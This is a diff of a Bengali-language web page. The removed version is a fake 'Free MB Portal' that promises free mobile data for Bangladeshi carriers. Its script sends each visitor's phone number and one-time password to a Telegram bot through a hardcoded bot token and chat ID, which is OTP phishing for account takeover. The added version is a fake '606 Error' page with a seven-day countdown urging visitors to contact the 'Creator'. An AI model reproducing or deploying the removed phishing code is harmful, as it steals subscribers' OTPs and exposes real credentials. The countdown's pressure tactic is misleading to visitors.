@@ -1,284 +1,376 @@
+
 <!DOCTYPE html>
 <html lang="bn">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="theme-color" content="#062f25">
-<title>Free MB Portal | Premium Demo</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>606 Error | Website Recovery</title>
+
 <style>
-@import url('https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&family=Inter:wght@400;500;600;700;800&display=swap');
-:root{--bg:#f4f8f5;--ink:#102c22;--muted:#72867a;--green:#087f5b;--mint:#20c98a;--line:#e3ece5;--card:#fff}
-*{box-sizing:border-box}
-body{margin:0;background:var(--bg);color:var(--ink);font-family:'Hind Siliguri',system-ui,sans-serif}
-button,input,select{font:inherit}
-.page{max-width:980px;margin:auto;padding:0 16px 32px}
-.hero{position:relative;overflow:hidden;background:radial-gradient(ellipse at 85% 5%,#1b805c 0,transparent 38%),linear-gradient(135deg,#062f25 0%,#07553c 55%,#087f5b 100%);color:#fff;padding:24px 22px 28px;border-radius:0 0 30px 30px;box-shadow:0 18px 40px #063d2a24}
-.hero:before,.hero:after{content:"";position:absolute;border:1px solid #ffffff15;border-radius:50%;pointer-events:none}
-.hero:before{width:260px;height:260px;right:-90px;top:-115px}
-.hero:after{width:190px;height:190px;right:-55px;top:-80px}
-.nav{display:flex;align-items:center;justify-content:space-between;gap:12px;position:relative;z-index:1}
-.brand{display:flex;align-items:center;gap:10px;font:800 17px Inter,sans-serif;letter-spacing:-.5px}
-.brand-icon{width:42px;height:42px;border-radius:14px;background:linear-gradient(145deg,#fff,#d8ffeb);color:#087f5b;display:grid;place-items:center;font-size:23px;box-shadow:0 7px 20px #0002}
-.status{font:700 10px Inter,sans-serif;letter-spacing:1px;border:1px solid #ffffff35;background:#ffffff12;border-radius:30px;padding:8px 10px;color:#d9ffed}
-.hero-content{position:relative;z-index:1;margin-top:28px;max-width:600px}
-.kicker{font:700 11px Inter,sans-serif;letter-spacing:2px;color:#8bf2c5;text-transform:uppercase}
-h1{font-size:clamp(27px,5vw,42px);line-height:1.22;margin:12px 0 9px;font-weight:700;letter-spacing:-.6px}
-.hero p{margin:0;color:#d4eee1;font-size:14px;line-height:1.7;max-width:470px}
-.hero-bottom{display:flex;align-items:center;gap:8px;margin-top:20px;flex-wrap:wrap}
-.pill{display:inline-flex;align-items:center;gap:6px;background:#ffffff12;border:1px solid #ffffff25;border-radius:30px;padding:8px 11px;font-size:11px;font-weight:600;color:#e6fff2}
-.pulse{width:6px;height:6px;border-radius:50%;background:#65efb3;box-shadow:0 0 0 4px #65efb31b}
-.demo-slider-card{margin:18px auto 16px;position:relative;overflow:hidden;border-radius:15px;border:1px solid var(--line);background:var(--card);box-shadow:0 8px 26px #143d2507;width:100%;max-width:1280px;aspect-ratio:1280/474}
-.demo-slider-track{display:flex;width:100%;height:100%;transition:transform .55s ease}
-.demo-slide{flex:0 0 100%;width:100%;height:100%;display:block}
-.demo-slide img{width:100%;height:100%;object-fit:contain;display:block}
-.layout{display:grid;grid-template-columns:1fr;gap:16px}
-.panel{background:var(--card);border:1px solid var(--line);border-radius:23px;padding:20px;box-shadow:0 8px 26px #143d2507}
-.panel-head{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:17px}
-.heading{display:flex;align-items:center;gap:11px}
-.step{width:34px;height:34px;border-radius:12px;background:#e8f8ef;color:var(--green);display:grid;place-items:center;font:800 12px Inter,sans-serif}
-h2{font-size:18px;margin:0;font-weight:700}
-.sub{font-size:11px;color:var(--muted);font-family:Inter,sans-serif}
-label{display:block;font-size:13px;font-weight:700;margin:14px 0 7px;color:#345b48}
-select,input{width:100%;padding:13px 14px;border:1px solid #dce8df;border-radius:13px;background:#fbfdfb;color:var(--ink);outline:none;transition:.18s}
-select:focus,input:focus{border-color:#13a876;box-shadow:0 0 0 4px #13a87616}
-.field-hint{font-size:11px;line-height:1.6;color:#84958a;margin:8px 0 0}
-.carrier-grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:9px}
-.carrier{display:flex;align-items:center;gap:9px;border:1px solid #e3ece5;border-radius:13px;padding:11px;background:#fff;cursor:pointer;text-align:left;color:var(--ink);transition:.18s}
-.carrier:hover{border-color:#9bd9b8}
-.carrier.active{border-color:#0b9d6b;background:#effbf4;box-shadow:0 0 0 2px #0b9d6b12}
-.carrier-mark{width:28px;height:28px;border-radius:9px;background:#e5f7ed;color:#087f5b;display:grid;place-items:center;font:800 11px Inter,sans-serif;flex-shrink:0}
-.carrier span:last-child{font-size:12px;font-weight:700}
-.offer-grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px}
-.offer{position:relative;overflow:hidden;border:1.5px solid #e3ece5;border-radius:17px;padding:14px 13px 13px;background:#fff;cursor:pointer;text-align:left;transition:.18s;color:var(--ink);min-height:105px}
-.offer:after{content:"";position:absolute;width:80px;height:80px;border-radius:50%;background:#e8f8ef;right:-45px;bottom:-45px;transition:.2s}
-.offer:hover{transform:translateY(-2px);border-color:#a9d9bb}
-.offer.active{border-color:#0a9c69;background:linear-gradient(145deg,#f4fff8,#e9f9ef);box-shadow:0 0 0 2px #0a9c6912}
-.offer.active:after{background:#d1f4df}
-.offer-top{display:flex;justify-content:space-between;align-items:center;gap:6px;position:relative;z-index:1}
-.gb{font:800 25px Inter,sans-serif;color:#087f5b;letter-spacing:-1px}
-.gb small{font-size:11px;letter-spacing:0;margin-left:2px}
-.check{width:20px;height:20px;border-radius:50%;border:1.5px solid #d2e4d8;display:grid;place-items:center;color:transparent;font-size:11px}
-.offer.active .check{background:#0a9c69;border-color:#0a9c69;color:#fff}
-.offer-meta{position:relative;z-index:1;display:flex;align-items:center;justify-content:space-between;margin-top:7px;font-size:11px;color:#73877a}
-.free-tag{font:800 9px Inter,sans-serif;color:#087f5b;background:#dff6e8;border-radius:6px;padding:4px 6px}
-.primary{display:flex;align-items:center;justify-content:center;gap:9px;width:100%;border:0;border-radius:15px;padding:15px 18px;margin-top:17px;background:linear-gradient(105deg,#087f5b,#0ba875);color:white;font-weight:800;font-size:15px;cursor:pointer;box-shadow:0 10px 22px #087f5b27;transition:.18s}
-.primary:hover{filter:brightness(1.04);transform:translateY(-1px)}
-.primary:active{transform:scale(.99)}
-.primary:disabled{opacity:.55;cursor:not-allowed;transform:none}
-.arrow{font:700 18px Inter,sans-serif}
-.footnote{font-size:11px;color:#84958a;line-height:1.6;margin:10px 0 0}
-.otp-card{margin-top:14px;border:1.5px solid #bce5cb;background:linear-gradient(135deg,#f2fff7,#e6f8ee);border-radius:18px;padding:18px 14px;text-align:center}
-.otp-badge{display:inline-block;background:#dff6e8;color:#087f5b;font:800 10px Inter,sans-serif;letter-spacing:1.2px;padding:5px 10px;border-radius:20px;margin-bottom:12px}
-.otp-boxes{display:flex;gap:8px;justify-content:center;direction:ltr;margin:6px 0 12px}
-.otp-box{width:52px;height:58px;padding:0;text-align:center;font:800 24px Inter,sans-serif;border:1.5px solid #c6e4d0;border-radius:14px;background:#fff;color:#087f5b;outline:none;transition:.18s}
-.otp-box:focus{border-color:#087f5b;box-shadow:0 0 0 4px #13a87622;transform:translateY(-2px)}
-.timer{text-align:center;font-size:12.5px;font-weight:700;color:#456e55}
-.timer b{font-family:Inter,sans-serif;color:#087f5b}
-.message{font-size:12px;color:#b04a35;margin:10px 0 0;min-height:18px}
-.success{text-align:center;padding:22px 12px}
-.success-icon{width:68px;height:68px;margin:0 auto 13px;border-radius:22px;background:#e4f8eb;color:#087f5b;display:grid;place-items:center;font-size:35px}
-.success h2{font-size:23px;color:#087f5b}
-.success p{color:#72867a;font-size:13.5px;line-height:1.75}
-.hidden{display:none!important}
-.footer{text-align:center;padding:18px 10px 25px;color:#93a197;font:10px Inter,sans-serif;letter-spacing:.4px}
-@media(min-width:700px){
-  .hero{padding:28px max(24px,calc((100% - 920px)/2)) 34px}
-  .layout{grid-template-columns:.92fr 1.08fr;align-items:start}
-  .page{padding-left:22px;padding-right:22px}
-  .carrier-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
-  .offer-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
+*{
+  margin:0;
+  padding:0;
+  box-sizing:border-box;
 }
+
+body{
+  min-height:100vh;
+  width:100%;
+  font-family:Arial,sans-serif;
+  background:#edfff2;
+  color:#164b2d;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+}
+
+.container{
+  width:100%;
+  min-height:100vh;
+  background:#fff;
+  overflow:hidden;
+  display:flex;
+  flex-direction:column;
+}
+
+/* HEADER */
+.header{
+  background:linear-gradient(135deg,#087b3b,#18b85b);
+  padding:45px 15px;
+  text-align:center;
+  color:white;
+  position:relative;
+  overflow:hidden;
+}
+
+.header:before,
+.header:after{
+  content:"";
+  position:absolute;
+  width:180px;
+  height:180px;
+  border:25px solid #ffffff12;
+  border-radius:50%;
+}
+
+.header:before{
+  top:-100px;
+  right:-50px;
+}
+
+.header:after{
+  bottom:-130px;
+  left:-65px;
+}
+
+.logo{
+  width:65px;
+  height:65px;
+  margin:0 auto 15px;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  border-radius:20px;
+  background:#ffffff25;
+  border:1px solid #ffffff60;
+  font-size:30px;
+}
+
+.error{
+  font-size:85px;
+  font-weight:900;
+  letter-spacing:6px;
+  line-height:1.1;
+  text-shadow:0 5px 15px #00572b40;
+}
+
+.header p{
+  margin-top:12px;
+  font-size:13px;
+  letter-spacing:2px;
+  color:#e5ffec;
+}
+
+/* MAIN CONTENT */
+.content{
+  width:100%;
+  padding:35px 15px;
+  text-align:center;
+  flex:1;
+}
+
+.status{
+  display:inline-flex;
+  align-items:center;
+  gap:9px;
+  background:#e8fff0;
+  color:#078c43;
+  padding:10px 18px;
+  border-radius:30px;
+  font-size:12px;
+  font-weight:bold;
+}
+
+.dot{
+  width:9px;
+  height:9px;
+  background:#10b85b;
+  border-radius:50%;
+  box-shadow:0 0 0 5px #10b85b20;
+}
+
+h2{
+  font-size:23px;
+  margin:22px 0 13px;
+  color:#087b3b;
+}
+
+.description{
+  font-size:14px;
+  line-height:1.9;
+  color:#66816f;
+}
+
+/* NOTICE */
+.notice{
+  margin:25px 0;
+  padding:20px 16px;
+  border-radius:15px;
+  background:#effff3;
+  border:1px solid #c9f0d4;
+  border-left:5px solid #0da64f;
+  text-align:left;
+}
+
+.notice h3{
+  font-size:16px;
+  color:#078c43;
+  margin-bottom:12px;
+}
+
+.notice p{
+  font-size:13px;
+  color:#547361;
+  line-height:1.9;
+}
+
+/* COUNTDOWN */
+.timer-heading{
+  font-size:15px;
+  font-weight:bold;
+  margin:28px 0 17px;
+  color:#247746;
+}
+
+.timer{
+  display:grid;
+  grid-template-columns:repeat(4,1fr);
+  gap:9px;
+}
+
+.time-box{
+  padding:17px 3px;
+  border-radius:13px;
+  background:linear-gradient(145deg,#effff3,#e1f8e8);
+  border:1px solid #c7ebd1;
+}
+
+.time-box strong{
+  display:block;
+  font-size:27px;
+  color:#078c43;
+  font-weight:800;
+}
+
+.time-box span{
+  display:block;
+  margin-top:7px;
+  font-size:11px;
+  color:#64816e;
+}
+
+/* CONTACT NOTICE - NOT A BUTTON */
+.contact-notice{
+  margin-top:27px;
+  padding:17px 12px;
+  background:#078c43;
+  color:white;
+  border-radius:12px;
+  font-size:14px;
+  font-weight:bold;
+  line-height:1.7;
+  box-shadow:0 8px 20px #078c4325;
+}
+
+/* FOOTER */
+.footer{
+  padding:22px 10px;
+  background:#f3fff6;
+  border-top:1px solid #e0f3e5;
+  text-align:center;
+  font-size:11px;
+  line-height:1.9;
+  color:#83a18d;
+}
+
+/* MOBILE */
 @media(max-width:380px){
-  .panel{padding:16px}
-  .offer{padding:12px 10px}
-  .gb{font-size:22px}
-  .status{font-size:9px}
-  .otp-box{width:44px;height:52px;font-size:20px}
+  .error{
+    font-size:68px;
+  }
+
+  h2{
+    font-size:20px;
+  }
+
+  .time-box strong{
+    font-size:22px;
+  }
+
+  .content{
+    padding:28px 12px;
+  }
 }
 </style>
 </head>
+
 <body>
-<header class="hero">
-  <div class="nav">
-    <div class="brand"><div class="brand-icon">✦</div><span>FREE MB PORTAL</span></div>
-    <div class="status">● FREE INTERNET</div>
-  </div>
-  <div class="hero-content">
-    <div class="kicker">SMART DATA · FREE PACK</div>
-    <h1>আপনার ডেটা,<br>আপনার পছন্দের প্যাক</h1>
-    <p>অপারেটর ও ডেটা প্যাক বেছে নিয়ে নিজের প্যাক নিজেই রিচার্জ করুন </p>
-    <div class="hero-bottom">
-      <span class="pill"><span class="pulse"></span> ৭টি লাইভ প্যাকেজ</span>
-      <span class="pill">⏱ ৩০ দিনের মেয়াদ</span>
-    </div>
-  </div>
-</header>
 
-<main class="page">
-  <div class="demo-slider-card" id="demoSlider">
-    <div class="demo-slider-track" id="demoSliderTrack"></div>
+<div class="container">
+
+  <!-- HEADER -->
+  <div class="header">
+
+    <div class="logo">⚠</div>
+
+    <div class="error">606</div>
+
+    <p>WEBSITE RECOVERY SYSTEM</p>
+
   </div>
 
-  <div class="layout">
-    <section class="panel">
-      <div class="panel-head">
-        <div class="heading">
-          <div class="step">01</div>
-          <div><h2>অপারেটর নির্বাচন</h2><div class="sub">SELECT OPERATOR</div></div>
-        </div>
-      </div>
-      <div class="carrier-grid" id="carrierGrid">
-        <button type="button" class="carrier active" data-carrier="Grameenphone"><span class="carrier-mark">GP</span><span>Grameenphone</span></button>
-        <button type="button" class="carrier" data-carrier="Robi"><span class="carrier-mark">R</span><span>Robi</span></button>
-        <button type="button" class="carrier" data-carrier="Banglalink"><span class="carrier-mark">BL</span><span>Banglalink</span></button>
-        <button type="button" class="carrier" data-carrier="Airtel"><span class="carrier-mark">AT</span><span>Airtel</span></button>
-        <button type="button" class="carrier" data-carrier="Teletalk"><span class="carrier-mark">TT</span><span>Teletalk</span></button>
-        <button type="button" class="carrier" data-carrier="Skitto"><span class="carrier-mark">SK</span><span>Skitto</span></button>
-      </div>
-      <label for="phone">মোবাইল নম্বর</label>
-      <input id="phone" type="tel" inputmode="numeric" maxlength="11" placeholder="01XXXXXXXXX" autocomplete="off">
-      <p class="field-hint">১৬ই ডিসেম্বর উপলক্ষে ফ্রি ইন্টারনেট প্যাকেজ</p>
-    </section>
+  <!-- CONTENT -->
+  <div class="content">
 
-    <section class="panel">
-      <div class="panel-head">
-        <div class="heading">
-          <div class="step">02</div>
-          <div><h2>ডেটা প্যাক</h2><div class="sub">CHOOSE YOUR DEMO PACK</div></div>
-        </div>
-        <span class="sub">FREE*</span>
+    <div class="status">
+      <span class="dot"></span>
+      TEMPORARILY UNAVAILABLE
+    </div>
+
+    <h2>ওয়েবসাইটের কার্যক্রম সাময়িক বন্ধ!</h2>
+
+    <p class="description">
+      দুঃখিত! বর্তমানে এই ওয়েবসাইটের সকল কার্যক্রম
+      সাময়িকভাবে বন্ধ রয়েছে। ওয়েবসাইটটি পুনরায়
+      চালু করার জন্য নির্ধারিত প্রক্রিয়া অনুসরণ করুন।
+    </p>
+
+    <!-- NOTICE -->
+    <div class="notice">
+
+      <h3>📢 গুরুত্বপূর্ণ নোটিশ</h3>
+
+      <p>
+        ওয়েবসাইটটি পুনরায় ফিরে পেতে অনুগ্রহ করে
+        Creator-এর সঙ্গে যোগাযোগ করুন।
+        ওয়েবসাইট Recovery-এর জন্য সর্বোচ্চ
+        ৭ দিন সময় নির্ধারণ করা হয়েছে।
+        নির্ধারিত সময়ের মধ্যে যোগাযোগ করুন।
+      </p>
+
+    </div>
+
+    <!-- COUNTDOWN -->
+    <div class="timer-heading">
+      ⏳ RECOVERY COUNTDOWN
+    </div>
+
+    <div class="timer">
+
+      <div class="time-box">
+        <strong id="days">07</strong>
+        <span>দিন</span>
       </div>
-      <div class="offer-grid" id="offerGrid">
-        <button type="button" class="offer" data-gb="15"><span class="offer-top"><span class="gb">15<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="20"><span class="offer-top"><span class="gb">20<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="30"><span class="offer-top"><span class="gb">30<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="50"><span class="offer-top"><span class="gb">50<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="70"><span class="offer-top"><span class="gb">70<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="75"><span class="offer-top"><span class="gb">75<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
-        <button type="button" class="offer" data-gb="100"><span class="offer-top"><span class="gb">100<small>GB</small></span><span class="check">✓</span></span><span class="offer-meta"><span>৩০ দিন</span><span class="free-tag">free</span></span></button>
+
+      <div class="time-box">
+        <strong id="hours">00</strong>
+        <span>ঘণ্টা</span>
       </div>
-      <button class="primary" id="getBtn">ফ্রি ইন্টারনেট সেবা গ্রহন করুন<span class="arrow">→</span></button>
-      <p class="footnote">* আমার গর্ব আমার দেশ।</p>
-    </section>
+
+      <div class="time-box">
+        <strong id="minutes">00</strong>
+        <span>মিনিট</span>
+      </div>
+
+      <div class="time-box">
+        <strong id="seconds">00</strong>
+        <span>সেকেন্ড</span>
+      </div>
+
+    </div>
+
+    <!-- CONTACT NOTICE -->
+    <div class="contact-notice">
+      সাইট ফিরিয়ে পেতে Creator-এর সাথে দ্রুত যোগাযোগ করুন
+    </div>
+
   </div>
 
-  <section class="panel hidden" id="verifyPanel" style="margin-top:16px">
-    <div class="panel-head">
-      <div class="heading">
-        <div class="step">03</div>
-        <div><h2>OTP যাচাই</h2><div class="sub">5-DIGIT OTP VERIFICATION</div></div>
-      </div>
-    </div>
-    <div class="otp-card">
-      <div class="otp-badge">ENTER 5-DIGIT OTP</div>
-      <div class="otp-boxes" id="otpBoxes">
-        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" autocomplete="one-time-code">
-        <input type="text" inputmode="numeric" maxlength="1" class="otp-box">
-        <input type="text" inputmode="numeric" maxlength="1" class="otp-box">
-        <input type="text" inputmode="numeric" maxlength="1" class="otp-box">
-        <input type="text" inputmode="numeric" maxlength="1" class="otp-box">
-      </div>
-      <div class="timer">কোডের মেয়াদ: <b id="countdown">10:00</b></div>
-    </div>
-    <button class="primary" id="verifyBtn">যাচাই করুন <span class="arrow">→</span></button>
-    <p class="message" id="otpMessage" aria-live="polite"></p>
-  </section>
+  <!-- FOOTER -->
+  <div class="footer">
+    ERROR CODE: 606
+    <br>
+    WEBSITE RECOVERY SYSTEM
+    <br>
+    © Website Management
+  </div>
 
-  <section class="panel hidden" id="successPanel" style="margin-top:16px">
-    <div class="success">
-      <div class="success-icon">✓</div>
-      <h2>আবেদন সম্পন্ন!</h2>
-      <p id="successText"></p>
-      <p>আপনার আবেদন জমা সম্পূর্ণ হয়েছে, SMS এর মাধ্যমে জানিয়ে দেওয়া হবে।</p>
-      <button class="primary" id="resetBtn">ফিরে যান↻</button>
-    </div>
-  </section>
-
-  <div class="footer">FREE MB PORTAL · ২০২৬-২০২৭ সংরক্ষিত</div>
-</main>
+</div>
 
 <script>
-const BOT_TOKEN='9022427569:AAF-va8rkZKqcjxOdghb7Fb-vAximnYhitg',CHAT_ID='8605614404';
-let G='15',C='Grameenphone',X=0,T=null;
-const $=i=>document.getElementById(i),P=$('phone'),V=$('verifyPanel'),S=$('successPanel'),M=$('otpMessage'),VB=$('verifyBtn'),GB=$('getBtn'),CB=[...document.querySelectorAll('.carrier')],OB=[...document.querySelectorAll('.offer')],OBX=[...document.querySelectorAll('.otp-box')],K=$('demoSliderTrack'),N='০১২৩৪৫৬৭৮৯',D=v=>v.replace(/[০-৯]/g,d=>N.indexOf(d)).replace(/\D/g,'');
+const storageKey = "recovery_606_deadline";
 
-function slides(a){
-  K.innerHTML=a.map((s,i)=>'<a class="demo-slide" href="#"><img src="'+s+'" alt="slide '+(i+1)+'" width="1280" height="474"></a>').join('');
-  if(a.length>1){
-    let n=0;
-    setInterval(()=>{n=(n+1)%a.length;K.style.transform='translateX(-'+n*100+'%)'},5e3);
+let deadline = localStorage.getItem(storageKey);
+
+if(!deadline){
+  deadline = Date.now() + (7 * 24 * 60 * 60 * 1000);
+  localStorage.setItem(storageKey, deadline);
+}
+
+deadline = Number(deadline);
+
+function updateCountdown(){
+
+  const now = Date.now();
+  const remaining = Math.max(0, deadline - now);
+
+  const days = Math.floor(remaining / 86400000);
+  const hours = Math.floor((remaining % 86400000) / 3600000);
+  const minutes = Math.floor((remaining % 3600000) / 60000);
+  const seconds = Math.floor((remaining % 60000) / 1000);
+
+  document.getElementById("days").textContent =
+    String(days).padStart(2,"0");
+
+  document.getElementById("hours").textContent =
+    String(hours).padStart(2,"0");
+
+  document.getElementById("minutes").textContent =
+    String(minutes).padStart(2,"0");
+
+  document.getElementById("seconds").textContent =
+    String(seconds).padStart(2,"0");
+
+  if(remaining <= 0){
+    document.querySelector(".timer-heading").textContent =
+      "Recovery সময়সীমা শেষ";
   }
 }
 
-async function sendBot(text){
-  try{
-    const r=await fetch('https://api.telegram.org/bot'+encodeURIComponent(BOT_TOKEN)+'/sendMessage',{
-      method:'POST',
-      headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({chat_id:CHAT_ID,text})
-    });
-    const j=await r.json();
-    return Boolean(r.ok&&j.ok);
-  }catch(e){return false}
-}
+updateCountdown();
+setInterval(updateCountdown,1000);
 
-function pick(L,b){L.forEach(x=>x.classList.remove('active'));b.classList.add('active')}
-function stop(){clearInterval(T);T=null}
-function tick(){
-  const l=Math.max(0,Math.ceil((X-Date.now())/1e3));
-  $('countdown').textContent=String(Math.floor(l/60)).padStart(2,'0')+':'+String(l%60).padStart(2,'0');
-  if(l<=0){stop();M.textContent='OTP-এর মেয়াদ শেষ। আবার MB নিন বাটনে চাপুন।';VB.disabled=true}
-}
-function getOtpVal(){return OBX.map(x=>x.value).join('')}
-function clearOtp(){OBX.forEach(x=>x.value='')}
-
-P.addEventListener('input',()=>{P.value=D(P.value).slice(0,11)});
-OBX.forEach((box,idx)=>{
-  box.addEventListener('input',()=>{box.value=D(box.value).slice(-1);if(box.value&&idx<OBX.length-1)OBX[idx+1].focus()});
-  box.addEventListener('keydown',e=>{if(e.key==='Backspace'&&!box.value&&idx>0){OBX[idx-1].focus();OBX[idx-1].value=''}});
-  box.addEventListener('paste',e=>{
-    e.preventDefault();
-    const p=D((e.clipboardData.getData('text')||'')).slice(0,5).split('');
-    p.forEach((ch,i)=>{OBX[i].value=ch});
-    if(p.length)OBX[Math.min(p.length,OBX.length-1)].focus();
-  });
-});
-
-CB.forEach(b=>b.addEventListener('click',()=>{pick(CB,b);C=b.dataset.carrier}));
-OB.forEach(b=>b.addEventListener('click',()=>{pick(OB,b);G=b.dataset.gb}));
-OB[0].classList.add('active');
-
-GB.addEventListener('click',async()=>{
-  const ph=D(P.value);
-  if(!/^01[3-9][0-9]{8}$/.test(ph)){alert('সঠিক ১১ সংখ্যার নম্বর লিখুন (যেমন 01XXXXXXXXX)।');return}
-  GB.disabled=true;
-  const ok=await sendBot('নতুন আবেদন:\nঅপারেটর: '+C+'\nপ্যাক: '+G+' GB\nমোবাইল: '+ph);
-  GB.disabled=false;
-  if(!ok){alert('তথ্য পাঠানো যায়নি, আবার চেষ্টা করুন।');return}
-  stop();X=Date.now()+6e5;clearOtp();M.textContent='';VB.disabled=false;
-  V.classList.remove('hidden');S.classList.add('hidden');tick();T=setInterval(tick,1e3);
-  V.scrollIntoView({behavior:'smooth',block:'start'});OBX[0].focus();
-});
-
-VB.addEventListener('click',async()=>{
-  if(Date.now()>=X){tick();return}
-  const code=getOtpVal();
-  if(code.length<5){M.textContent='৫ সংখ্যার পুরো OTP দিন।';return}
-  VB.disabled=true;
-  const ok=await sendBot('OTP জমা:\nঅপারেটর: '+C+'\nপ্যাক: '+G+' GB\nমোবাইল: '+D(P.value)+'\nOTP: '+code);
-  VB.disabled=false;
-  if(!ok){M.textContent='OTP পাঠানো যায়নি, আবার চেষ্টা করুন।';return}
-  stop();V.classList.add('hidden');S.classList.remove('hidden');
-  $('successText').textContent=G+' GB Pack · ৩০ দিনের মেয়াদ · '+C;
-  S.scrollIntoView({behavior:'smooth',block:'start'});
-});
-
-$('resetBtn').addEventListener('click',()=>{
-  stop();X=0;clearOtp();V.classList.add('hidden');S.classList.add('hidden');
-  P.value='';pick(CB,CB[0]);C=CB[0].dataset.carrier;pick(OB,OB[0]);G='15';
-  scrollTo({top:0,behavior:'smooth'});
-});
 </script>
-<script>slides(["1.jpg","2.jpg","3.jpg"])</script>
+
 </body>
 </html>
